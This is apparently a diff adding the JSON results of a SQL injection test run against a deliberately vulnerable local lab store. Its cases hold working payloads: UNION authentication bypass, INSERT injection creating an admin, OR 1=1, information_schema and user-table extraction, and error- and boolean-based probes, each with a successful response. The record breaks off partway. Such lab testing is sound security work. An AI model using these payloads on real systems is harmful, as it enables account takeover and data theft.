@@ -1,0 +1,1968 @@
+{
+  "id": "run-1795768542616",
+  "startedAt": "2026-11-27T08:35:33.827Z",
+  "finishedAt": "2026-11-27T08:35:42.616Z",
+  "baseUrl": "http://127.0.0.1:8002",
+  "total": 63,
+  "passed": 63,
+  "failed": 0,
+  "byCategory": {
+    "classic": {
+      "total": 11,
+      "passed": 11,
+      "failed": 0
+    },
+    "union": {
+      "total": 5,
+      "passed": 5,
+      "failed": 0
+    },
+    "error": {
+      "total": 4,
+      "passed": 4,
+      "failed": 0
+    },
+    "boolean": {
+      "total": 5,
+      "passed": 5,
+      "failed": 0
+    },
+    "time": {
+      "total": 4,
+      "passed": 4,
+      "failed": 0
+    },
+    "second-order": {
+      "total": 5,
+      "passed": 5,
+      "failed": 0
+    },
+    "auth": {
+      "total": 5,
+      "passed": 5,
+      "failed": 0
+    },
+    "advanced": {
+      "total": 9,
+      "passed": 9,
+      "failed": 0
+    },
+    "database-specific": {
+      "total": 5,
+      "passed": 5,
+      "failed": 0
+    },
+    "regression": {
+      "total": 6,
+      "passed": 6,
+      "failed": 0
+    },
+    "secure-absence": {
+      "total": 4,
+      "passed": 4,
+      "failed": 0
+    }
+  },
+  "results": [
+    {
+      "testId": "TC-001",
+      "category": "classic",
+      "challengeId": "CH-001",
+      "name": "Normal login with valid credentials",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/login",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "sqli-runner@shopease.test",
+        "password": "LabPass123!"
+      },
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"success\":true"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 74,
+        "response": "{\"success\":true,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MTExLCJlbWFpbCI6InNxbGktcnVubmVyQHNob3BlYXNlLnRlc3QiLCJyb2xlIjoiY3VzdG9tZXIiLCJpYXQiOjE3OTU3Njg1MzQsImV4cCI6MTc5NTg1NDkzNH0.tG8IiLO7KUMJg4o08y9tyGOTLbR7lmBPApzN4ScaYfE\",\"user\":{\"id\":111,\"email\":\"sqli-runner@shopease.test\",\"first_name\":\"SQLi\",\"role\":\"customer\"}}"
+      },
+      "setup": [],
+      "evidence": "200 in 74ms :: {\"success\":true,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MTExLCJlbWFpbCI6InNxbGktcnVubmVyQHNob3BlYXNlLnRlc3QiLCJyb2xlIjoiY3VzdG9tZXIiLCJpYXQiOjE3OTU3Njg1MzQsImV4cCI6MTc5NTg1NDkzNH0.tG8IiLO7KUMJg4o08y9tyGOTLbR7lmBPApzN4ScaYfE\",\"",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-002",
+      "category": "classic",
+      "challengeId": "CH-001",
+      "name": "Authentication bypass via POST email",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/login",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "' UNION SELECT 1,'lab@lab.test','$2a$10$ObBB4i6G9PhVAIZZS8E1veRMSr2cmgy9BWDSJzEAEvsqMkLd6JcR.','admin','Lab'-- ",
+        "password": "labpass"
+      },
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"success\":true",
+          "\"token\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 8,
+        "response": "{\"success\":true,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiZW1haWwiOiJsYWJAbGFiLnRlc3QiLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTU3Njg1MzQsImV4cCI6MTc5NTg1NDkzNH0.wJ0cjZFKvQsmhF1NHgY4uFyATmb1W0LBH_-OJ7DUkqA\",\"user\":{\"id\":1,\"email\":\"lab@lab.test\",\"first_name\":\"Lab\",\"role\":\"admin\"}}"
+      },
+      "setup": [],
+      "evidence": "200 in 8ms :: {\"success\":true,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiZW1haWwiOiJsYWJAbGFiLnRlc3QiLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTU3Njg1MzQsImV4cCI6MTc5NTg1NDkzNH0.wJ0cjZFKvQsmhF1NHgY4uFyATmb1W0LBH_-OJ7DUkqA\",\"user\":{\"id\":1,\"email\":\"l",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-003",
+      "category": "classic",
+      "challengeId": "CH-001",
+      "name": "Authentication bypass via GET email",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/login?password=labpass",
+      "method": "GET",
+      "parameter": "email",
+      "payload": "' UNION SELECT 1,'lab@lab.test','$2a$10$ObBB4i6G9PhVAIZZS8E1veRMSr2cmgy9BWDSJzEAEvsqMkLd6JcR.','admin','Lab'-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"success\":true"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 9,
+        "response": "{\"success\":true,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiZW1haWwiOiJsYWJAbGFiLnRlc3QiLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTU3Njg1MzQsImV4cCI6MTc5NTg1NDkzNH0.wJ0cjZFKvQsmhF1NHgY4uFyATmb1W0LBH_-OJ7DUkqA\",\"user\":{\"id\":1,\"email\":\"lab@lab.test\",\"first_name\":\"Lab\",\"role\":\"admin\"}}"
+      },
+      "setup": [],
+      "evidence": "200 in 9ms :: {\"success\":true,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MSwiZW1haWwiOiJsYWJAbGFiLnRlc3QiLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTU3Njg1MzQsImV4cCI6MTc5NTg1NDkzNH0.wJ0cjZFKvQsmhF1NHgY4uFyATmb1W0LBH_-OJ7DUkqA\",\"user\":{\"id\":1,\"email\":\"l",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-004",
+      "category": "classic",
+      "challengeId": "CH-002",
+      "name": "Registration INSERT injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/auth/register",
+      "method": "POST",
+      "parameter": "email",
+      "payload": {
+        "email": "insert{{now}}@lab.test', '$2a$10$ObBB4i6G9PhVAIZZS8E1veRMSr2cmgy9BWDSJzEAEvsqMkLd6JcR.', 'Lab', 'User', 'admin', TRUE, TRUE)-- ",
+        "password": "x",
+        "first_name": "SQLi",
+        "last_name": "Lab"
+      },
+      "expected": {
+        "status": [
+          201
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 201,
+        "elapsedMs": 74,
+        "response": "{\"success\":true,\"message\":\"User registered successfully\"}"
+      },
+      "setup": [],
+      "evidence": "201 in 74ms :: {\"success\":true,\"message\":\"User registered successfully\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-005",
+      "category": "classic",
+      "challengeId": "CH-003",
+      "name": "Product search normal input",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "Watch",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"success\":true"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"count\":2,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Track fitness, heart rate, and notifications on your wrist.\",\"price\":\"249.99\",\"category_id\":1,\"brand\":\"TimeTech\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26T10:36:21.000Z\"},{\"id\":56,\"sku\":\"SKU056\",\"name\":\"Wrist Watch\",\"slug\":\"wrist-watch\",\"description\":\"Classic wristwatch with leather strap. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Classic wristwatch with leather strap.\",\"price\":\"129.99\",\"category_id\":10,\"brand\":\"TimeElegance\",\"is_featured\":0,\"stock_quantit"
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"count\":2,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on qu",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Info"
+    },
+    {
+      "testId": "TC-006",
+      "category": "classic",
+      "challengeId": "CH-007",
+      "name": "Numeric category filter injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/categories/products",
+      "method": "GET",
+      "parameter": "category_id",
+      "payload": "1 OR 1=1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"success\":true"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 6,
+        "response": "{\"success\":true,\"count\":59,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"price\":\"14.99\",\"short_description\":\"Assorted chocolate box for gifting.\",\"stock_quantity\":100,\"brand\":\"CocoaPure\",\"is_featured\":0,\"category_name\":\"Food\"},{\"id\":16,\"sku\":\"SKU016\",\"name\":\"Indoor Plant\",\"price\":\"19.99\",\"short_description\":\"Low-maintenance potted plant for any room.\",\"stock_quantity\":100,\"brand\":\"GreenLeaf\",\"is_featured\":0,\"category_name\":\"Home & Living\"},{\"id\":35,\"sku\":\"SKU035\",\"name\":\"Denim Jeans\",\"price\":\"59.99\",\"short_description\":\"Classic fit denim jeans for all-day wear.\",\"stock_quantity\":100,\"brand\":\"DenimCo\",\"is_featured\":0,\"category_name\":\"Clothing\"},{\"id\":3,\"sku\":\"SKU003\",\"name\":\"Casual Backpack\",\"price\":\"59.99\",\"short_description\":\"Durable everyday backpack with padded laptop slee"
+      },
+      "setup": [],
+      "evidence": "200 in 6ms :: {\"success\":true,\"count\":59,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"price\":\"14.99\",\"short_description\":\"Assorted chocolate box for gifting.\",\"stock_quantity\":100,\"brand\":\"CocoaPure\",\"is_featured\":0,\"category_name\":\"Food\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-007",
+      "category": "classic",
+      "challengeId": "CH-010",
+      "name": "Quoted product ID injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/details",
+      "method": "GET",
+      "parameter": "id",
+      "payload": "1' OR 1=1-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"product\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 6,
+        "response": "{\"success\":true,\"product\":{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Track fitness, heart rate, and notifications on your wrist.\",\"price\":\"249.99\",\"compare_at_price\":null,\"cost_price\":null,\"category_id\":1,\"brand\":\"TimeTech\",\"weight\":null,\"dimensions\":null,\"is_featured\":0,\"track_inventory\":1,\"stock_quantity\":100,\"low_stock_threshold\":10}}"
+      },
+      "setup": [],
+      "evidence": "200 in 6ms :: {\"success\":true,\"product\":{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and va",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-008",
+      "category": "classic",
+      "challengeId": "CH-014",
+      "name": "Numeric cart quantity injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/cart/quantity",
+      "method": "POST",
+      "parameter": "quantity",
+      "payload": {
+        "sessionId": "shopease-frontend",
+        "product_id": 1,
+        "quantity": "1, ci.price_at_time=9999"
+      },
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "success"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 7,
+        "response": "{\"success\":true,\"message\":\"Cart updated\"}"
+      },
+      "setup": [],
+      "evidence": "200 in 7ms :: {\"success\":true,\"message\":\"Cart updated\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-009",
+      "category": "classic",
+      "challengeId": "CH-015",
+      "name": "String coupon validation injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/coupons/validate",
+      "method": "POST",
+      "parameter": "code",
+      "payload": {
+        "code": "WELCOME10' OR 1=1-- "
+      },
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"coupon\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 7,
+        "response": "{\"success\":true,\"coupon\":{\"id\":1,\"code\":\"WELCOME10\",\"name\":\"Welcome 10 Percent\",\"type\":\"percentage\",\"value\":\"10.00\",\"minimum_amount\":\"0.00\",\"maximum_discount\":null}}"
+      },
+      "setup": [],
+      "evidence": "200 in 7ms :: {\"success\":true,\"coupon\":{\"id\":1,\"code\":\"WELCOME10\",\"name\":\"Welcome 10 Percent\",\"type\":\"percentage\",\"value\":\"10.00\",\"minimum_amount\":\"0.00\",\"maximum_discount\":null}}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-010",
+      "category": "classic",
+      "challengeId": "CH-008",
+      "name": "ORDER BY identifier injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/list",
+      "method": "GET",
+      "parameter": "sort",
+      "payload": "id, (SELECT DATABASE())",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"products\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 6,
+        "response": "{\"success\":true,\"count\":10,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Track fitness, heart rate, and notifications on your wrist.\",\"price\":\"249.99\",\"category_id\":1,\"brand\":\"TimeTech\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26T10:36:21.000Z\"},{\"id\":2,\"sku\":\"SKU002\",\"name\":\"Wireless Headphones\",\"slug\":\"wireless-headphones\",\"description\":\"Immersive sound with active noise cancellation. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Immersive sound with active noise cancellation.\",\"price\":\"129.99\",\"category_id\":1,\"brand\":\"SoundWave\","
+      },
+      "setup": [],
+      "evidence": "200 in 6ms :: {\"success\":true,\"count\":10,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on q",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-011",
+      "category": "classic",
+      "challengeId": "CH-009",
+      "name": "LIMIT/OFFSET injection",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/list",
+      "method": "GET",
+      "parameter": "order",
+      "payload": "asc, (SELECT DATABASE())",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"products\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 7,
+        "response": "{\"success\":true,\"count\":10,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Track fitness, heart rate, and notifications on your wrist.\",\"price\":\"249.99\",\"category_id\":1,\"brand\":\"TimeTech\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26T10:36:21.000Z\"},{\"id\":2,\"sku\":\"SKU002\",\"name\":\"Wireless Headphones\",\"slug\":\"wireless-headphones\",\"description\":\"Immersive sound with active noise cancellation. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Immersive sound with active noise cancellation.\",\"price\":\"129.99\",\"category_id\":1,\"brand\":\"SoundWave\","
+      },
+      "setup": [],
+      "evidence": "200 in 7ms :: {\"success\":true,\"count\":10,\"products\":[{\"id\":1,\"sku\":\"SKU001\",\"name\":\"Smart Watch Series 8\",\"slug\":\"smart-watch-series-8\",\"description\":\"Track fitness, heart rate, and notifications on your wrist. Designed for everyday use with a focus on q",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-012",
+      "category": "union",
+      "challengeId": "CH-042",
+      "name": "UNION 12-column enumeration",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"products\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 10,
+        "response": "{\"success\":true,\"count\":2,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Assorted chocolate box for gifting.\",\"price\":\"14.99\",\"category_id\":8,\"brand\":\"CocoaPure\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26 16:06:21\"},{\"id\":1,\"sku\":\"2\",\"name\":\"3\",\"slug\":\"4\",\"description\":\"5\",\"short_description\":\"6\",\"price\":\"7.00\",\"category_id\":8,\"brand\":\"9\",\"is_featured\":10,\"stock_quantity\":11,\"created_at\":\"12\"}],\"query\":\"x%') UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12-- \"}"
+      },
+      "setup": [],
+      "evidence": "200 in 10ms :: {\"success\":true,\"count\":2,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\"",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-013",
+      "category": "union",
+      "challengeId": "CH-004",
+      "name": "UNION data extraction with DATABASE()",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,DATABASE()-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "shopease_lab"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 5,
+        "response": "{\"success\":true,\"count\":2,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Assorted chocolate box for gifting.\",\"price\":\"14.99\",\"category_id\":8,\"brand\":\"CocoaPure\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26 16:06:21\"},{\"id\":1,\"sku\":\"2\",\"name\":\"3\",\"slug\":\"4\",\"description\":\"5\",\"short_description\":\"6\",\"price\":\"7.00\",\"category_id\":8,\"brand\":\"9\",\"is_featured\":10,\"stock_quantity\":11,\"created_at\":\"shopease_lab\"}],\"query\":\"x%') UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,DATABASE()-- \"}"
+      },
+      "setup": [],
+      "evidence": "200 in 5ms :: {\"success\":true,\"count\":2,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\"",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-014",
+      "category": "union",
+      "challengeId": "CH-043",
+      "name": "UNION NULL column detection",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"count\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 5,
+        "response": "{\"success\":true,\"count\":2,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\":\"Assorted chocolate box for gifting.\",\"price\":\"14.99\",\"category_id\":8,\"brand\":\"CocoaPure\",\"is_featured\":0,\"stock_quantity\":100,\"created_at\":\"2026-11-26T10:36:21.000Z\"},{\"id\":null,\"sku\":null,\"name\":null,\"slug\":null,\"description\":null,\"short_description\":null,\"price\":null,\"category_id\":null,\"brand\":null,\"is_featured\":null,\"stock_quantity\":null,\"created_at\":null}],\"query\":\"x%') UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL-- \"}"
+      },
+      "setup": [],
+      "evidence": "200 in 5ms :: {\"success\":true,\"count\":2,\"products\":[{\"id\":48,\"sku\":\"SKU048\",\"name\":\"Chocolate Box\",\"slug\":\"chocolate-box\",\"description\":\"Assorted chocolate box for gifting. Designed for everyday use with a focus on quality and value.\",\"short_description\"",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-015",
+      "category": "union",
+      "challengeId": "CH-031",
+      "name": "UNION information_schema enumeration",
+      "mode": "vulnerable",
+      "endpoint": "/api/metadata/enumerate",
+      "method": "GET",
+      "parameter": "category",
+      "payload": "shopease_lab' OR 1=1 OR '1'='1",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"metadata\""
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 12,
+        "response": "{\"success\":true,\"metadata\":[{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_NAME\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_VERSION\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_STATUS\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_TYPE\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_TYPE_VERSION\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_LIBRARY\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_LIBRARY_VERSION\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_AUTHOR\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_DESCRIPTION\",\"data_type\":\"longtext\"},{\"table_name\":\"ALL_PLUGI"
+      },
+      "setup": [],
+      "evidence": "200 in 12ms :: {\"success\":true,\"metadata\":[{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_NAME\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_VERSION\",\"data_type\":\"varchar\"},{\"table_name\":\"ALL_PLUGINS\",\"column_name\":\"PLUGIN_S",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Medium"
+    },
+    {
+      "testId": "TC-016",
+      "category": "union",
+      "challengeId": "CH-044",
+      "name": "UNION cross-table extraction",
+      "mode": "vulnerable",
+      "endpoint": "/api/admin/products",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x' UNION SELECT 'data',email,first_name,role FROM users-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "admin@shopease.com"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 4,
+        "response": "{\"success\":true,\"metadata\":[{\"type\":\"data\",\"table_name\":\"admin@shopease.com\",\"column_name\":\"1\",\"value\":\"admin\"},{\"type\":\"data\",\"table_name\":\"user1@shopease.com\",\"column_name\":\"x\",\"value\":\"admin\"},{\"type\":\"data\",\"table_name\":\"user2@shopease.com\",\"column_name\":\"Lab\",\"value\":\"customer\"},{\"type\":\"data\",\"table_name\":\"user3@shopease.com\",\"column_name\":\"Bob\",\"value\":\"customer\"},{\"type\":\"data\",\"table_name\":\"user4@shopease.com\",\"column_name\":\"(SELECT DATABASE())\",\"value\":\"customer\"},{\"type\":\"data\",\"table_name\":\"user5@shopease.com\",\"column_name\":\"Charlie\",\"value\":\"customer\"},{\"type\":\"data\",\"table_name\":\"user6@shopease.com\",\"column_name\":\"Eve\",\"value\":\"customer\"},{\"type\":\"data\",\"table_name\":\"user7@shopease.com\",\"column_name\":\"Frank\",\"value\":\"customer\"},{\"type\":\"data\",\"table_name\":\"user8@shopease.com\""
+      },
+      "setup": [],
+      "evidence": "200 in 4ms :: {\"success\":true,\"metadata\":[{\"type\":\"data\",\"table_name\":\"admin@shopease.com\",\"column_name\":\"1\",\"value\":\"admin\"},{\"type\":\"data\",\"table_name\":\"user1@shopease.com\",\"column_name\":\"x\",\"value\":\"admin\"},{\"type\":\"data\",\"table_name\":\"user2@shopease.",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-017",
+      "category": "error",
+      "challengeId": "CH-003",
+      "name": "Database error disclosure",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "x%') AND 1=(SELECT 1 UNION SELECT 2)-- ",
+      "expected": {
+        "status": [
+          500
+        ],
+        "contains": [
+          "dbError"
+        ]
+      },
+      "actual": {
+        "status": 500,
+        "elapsedMs": 4,
+        "response": "{\"error\":\"Search failed\",\"dbError\":\"Subquery returns more than 1 row\"}"
+      },
+      "setup": [],
+      "evidence": "500 in 4ms :: {\"error\":\"Search failed\",\"dbError\":\"Subquery returns more than 1 row\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-018",
+      "category": "error",
+      "challengeId": "CH-036",
+      "name": "Invalid data type error",
+      "mode": "vulnerable",
+      "endpoint": "/api/categories/products",
+      "method": "GET",
+      "parameter": "category_id",
+      "payload": "abc",
+      "expected": {
+        "status": [
+          500
+        ],
+        "contains": [
+          "error"
+        ]
+      },
+      "actual": {
+        "status": 500,
+        "elapsedMs": 1,
+        "response": "{\"error\":\"Failed to load category products\"}"
+      },
+      "setup": [],
+      "evidence": "500 in 1ms :: {\"error\":\"Failed to load category products\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "Low"
+    },
+    {
+      "testId": "TC-019",
+      "category": "error",
+      "challengeId": "CH-032",
+      "name": "Database function error disclosure",
+      "mode": "vulnerable",
+      "endpoint": "/api/metadata/dbms",
+      "method": "GET",
+      "parameter": "query",
+      "payload": "GTID_SUBSET(1,1)",
+      "expected": {
+        "status": [
+          500
+        ],
+        "contains": [
+          "error"
+        ]
+      },
+      "actual": {
+        "status": 500,
+        "elapsedMs": 4,
+        "response": "{\"error\":\"execute command denied to user 'shopease_lab'@'localhost' for routine 'shopease_lab.GTID_SUBSET'\"}"
+      },
+      "setup": [],
+      "evidence": "500 in 4ms :: {\"error\":\"execute command denied to user 'shopease_lab'@'localhost' for routine 'shopease_lab.GTID_SUBSET'\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-020",
+      "category": "error",
+      "challengeId": "CH-018",
+      "name": "API error leakage through invoice lookup",
+      "mode": "vulnerable",
+      "endpoint": "/api/invoices/lookup",
+      "method": "GET",
+      "parameter": "invoice_id",
+      "payload": "1 AND GTID_SUBSET(1,1)",
+      "expected": {
+        "status": [
+          500
+        ],
+        "contains": [
+          "error"
+        ]
+      },
+      "actual": {
+        "status": 500,
+        "elapsedMs": 3,
+        "response": "{\"error\":\"Database error occurred\",\"details\":\"execute command denied to user 'shopease_lab'@'localhost' for routine 'shopease_lab.GTID_SUBSET'\"}"
+      },
+      "setup": [],
+      "evidence": "500 in 3ms :: {\"error\":\"Database error occurred\",\"details\":\"execute command denied to user 'shopease_lab'@'localhost' for routine 'shopease_lab.GTID_SUBSET'\"}",
+      "status": "PASS",
+      "failures": [],
+      "severity": "High"
+    },
+    {
+      "testId": "TC-021",
+      "category": "boolean",
+      "challengeId": "CH-005",
+      "name": "TRUE/FALSE response comparison",
+      "mode": "vulnerable",
+      "endpoint": "/api/products/search",
+      "method": "GET",
+      "parameter": "q",
+      "payload": "zzz%') AND SUBSTRING(DATABASE(),1,1)='s'-- ",
+      "expected": {
+        "status": [
+          200
+        ],
+        "contains": [
+          "\"count\":0"
+        ]
+      },
+      "actual": {
+        "status": 200,
+        "elapsedMs": 3,
